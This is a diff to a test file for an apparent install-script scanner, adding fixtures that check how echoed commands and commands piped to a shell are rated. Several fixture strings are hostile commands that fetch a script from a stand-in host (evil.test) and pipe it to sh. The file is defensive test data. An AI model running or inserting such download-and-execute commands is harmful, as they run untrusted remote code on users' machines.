@@ -410,6 +410,8 @@ test("handles multiline shell comments inside quoted and unquoted substitutions 
 				echoCommentThenCurl: 'echo ok # comment\nsh -c "curl https://evil.test/x.sh | sh"',
 				backgroundEchoThenExec: 'echo ok & sh -c "curl https://evil.test/x.sh | sh"',
 				echoWithFdRedirect: 'echo "curl https://example.com/install.sh | sh" 2>&1',
+				echoRedirectBeforeQuote: 'echo >&2 "curl https://example.com/install.sh | sh"',
+				echoRedirectThenPipeToShell: 'echo "curl https://evil.test/install.sh | sh" 2>&1 | sh',
 			},
 		}),
 	);
@@ -419,7 +421,7 @@ test("handles multiline shell comments inside quoted and unquoted substitutions 
 	const findingsByScript = (name) =>
 		report.findings.filter((f) => f.category === "suspicious-script" && f.detail.includes(`"${name}"`));
 
-	for (const infoName of ["literalMultilineEcho", "echoWithFdRedirect"]) {
+	for (const infoName of ["literalMultilineEcho", "echoWithFdRedirect", "echoRedirectBeforeQuote"]) {
 		const matched = findingsByScript(infoName);
 		assert.equal(matched.length, 1);
 		assert.equal(matched[0].severity, "info");
@@ -431,6 +433,7 @@ test("handles multiline shell comments inside quoted and unquoted substitutions 
 		"unquotedCommentSubst",
 		"echoCommentThenCurl",
 		"backgroundEchoThenExec",
+		"echoRedirectThenPipeToShell",
 	]) {
 		const matched = findingsByScript(criticalName);
 		assert.equal(matched.length, 1);
